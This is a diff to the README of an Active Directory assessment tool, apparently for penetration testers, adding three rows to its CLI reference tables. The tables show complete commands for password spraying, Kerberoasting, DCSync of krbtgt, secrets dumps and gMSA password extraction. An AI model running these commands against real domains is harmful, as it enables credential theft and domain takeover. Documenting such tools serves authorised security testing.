@@ -16,7 +16,7 @@
   &nbsp;·&nbsp;
   <a href="https://adhammer.dev/knowledge/"><strong>AUDIT GUIDES</strong></a>
   &nbsp;·&nbsp;
-  <a href="#cli-methods"><strong>CLI METHODS</strong></a>
+  <a href="#cli-methods-79"><strong>CLI METHODS</strong></a>
   &nbsp;·&nbsp;
   <a href="#10-starting-workflows"><strong>10 STARTING WORKFLOWS</strong></a>
   &nbsp;·&nbsp;
@@ -341,9 +341,9 @@ or stale objects can affect the result; validate the inventory with its owners.
 
 </details>
 
-<a id="cli-methods-78"></a>
+<a id="cli-methods-79"></a>
 
-## CLI methods
+## CLI methods (79)
 
 These examples do not grant permission to assess a target. Names ending in
 `.local` can resolve in real environments. Do not paste these commands unchanged.
@@ -365,7 +365,7 @@ Full help on any verb:
 | `man` | Render man page (roff) to stdout | `adhammer man \| sudo tee /usr/share/man/man1/adhammer.1` |
 | `setup krb5` | Write a working krb5.conf | `adhammer setup krb5 --realm CORP.LOCAL --dc dc.corp.local --out ~/.krb5.conf` |
 
-### enum — read-only enumeration
+### enum (23) — read-only enumeration
 
 | Verb | What it does | Example |
 |:--|:--|:--|
@@ -375,6 +375,7 @@ Full help on any verb:
 | `enum dns` | LDAP-integrated DNS zones dump | `adhammer enum dns --url ldaps://dc.corp.local:636 --user Administrator --password @file:./pw --insecure` |
 | `enum adcs` | AD CS templates + CAs inventory | `adhammer enum adcs --url ldaps://dc.corp.local:636 --user Administrator --password @file:./pw --insecure` |
 | `enum esc` | Read CA registry settings | `adhammer enum esc --help` |
+| `enum esc8-epa` | ESC8 web-enrollment channel-binding (EPA) probe — opt-in, active | `adhammer enum esc8-epa --host ca.corp.local` |
 | `enum posture` | DC posture: SMB signing / channel binding / LDAP integrity | `adhammer enum posture --host dc.corp.local --domain corp.local --user Administrator --password @file:./pw` |
 | `enum sessions` | Logon sessions over NetSessionEnum | `adhammer enum sessions --host dc.corp.local --domain corp.local --user Administrator --password @file:./pw` |
 | `enum wkssvc` | WKSSVC transports + WKS info | `adhammer enum wkssvc --host dc.corp.local --domain corp.local --user Administrator --password @file:./pw` |
@@ -392,7 +393,7 @@ Full help on any verb:
 | `enum ldap-users` | Anonymous LDAP user listing | `adhammer enum ldap-users --url ldap://dc.corp.local --anon` |
 | `enum anon-services` | rsync / FTP / TFTP anonymous probes | `adhammer enum anon-services --host 192.0.2.10` |
 
-### attack — active, grouped by intent
+### attack (37) — active, grouped by intent
 
 <details open>
 <summary><strong>Kerberos & credentials (10)</strong> — roast, spray, TGT, DCSync, dumps, hash unmasks</summary>
@@ -402,6 +403,7 @@ Full help on any verb:
 | `attack roast` | AS-REP roast + Kerberoast (hashcat output) | `adhammer attack roast --url ldaps://dc.corp.local:636 --user Administrator --password @file:./pw --insecure --kdc dc.corp.local` |
 | `attack spray` | Kerberos password spray + user enum | `adhammer attack spray --kdc dc.corp.local --realm CORP.LOCAL --userlist users.txt --password 'Winter2026!'` |
 | `attack asktgt` | Ask-TGT → reusable ccache | `adhammer attack asktgt --user Administrator --realm CORP.LOCAL --kdc dc.corp.local --password @file:./pw --out admin.ccache` |
+| `attack pre2k` | Pre-Windows-2000 computer default-password check (AS-REQ → TGT) | `adhammer attack pre2k --realm CORP.LOCAL --kdc dc.corp.local --computers computers.txt` |
 | `attack dcsync` | DRSUAPI replication → creds (password OR **`--nt-hash`**) | `adhammer attack dcsync --host dc.corp.local --domain corp.local --user Administrator --nt-hash @file:./admin.nt --target krbtgt` |
 | `attack secretsdump` | Full SAM/LSA/NTDS dump | `adhammer attack secretsdump --host dc.corp.local --domain corp.local --user Administrator --password @file:./pw` |
 | `attack gmsa` | gMSA managed-password extraction | `adhammer attack gmsa --url ldaps://dc.corp.local:636 --user Administrator --password @file:./pw --insecure --target gmsa_svc` |
@@ -504,6 +506,7 @@ Full help on any verb:
 | `kerb trust-dump` | Enumerate cross-forest trusts | `adhammer kerb trust-dump --url ldaps://dc.corp.local:636 --user Administrator --password @file:./pw --insecure` |
 | `creds gpp-decrypt` | MS14-025 cpassword → plaintext | `adhammer creds gpp-decrypt 'edBSHOwhZLTjt/QS9FeIcJ83mjWA98gw9guKOhJOdcqh...'` |
 | `creds kdbx-extract` | KDBX4 decrypt with known master password | `adhammer creds kdbx-extract --file vault.kdbx --password @file:./master.pw` |
+| `creds pwquality` | Offline password-quality audit over an admin-supplied hash dump | `adhammer creds pwquality --dump ./secretsdump.txt` |
 | `check adcs` | Review certificate template configuration | `adhammer check adcs --help` |
 | `check wdigest` | UseLogonCredential registry check | `adhammer check wdigest --host target.corp.local --domain corp.local --user Administrator --password @file:./pw` |
 | `ldap auth` | Cert-based LDAPS bind (SASL EXTERNAL) | `adhammer ldap auth --host dc.corp.local --port 636 --pfx admin.pfx --pfx-password @file:./pfxpw` |
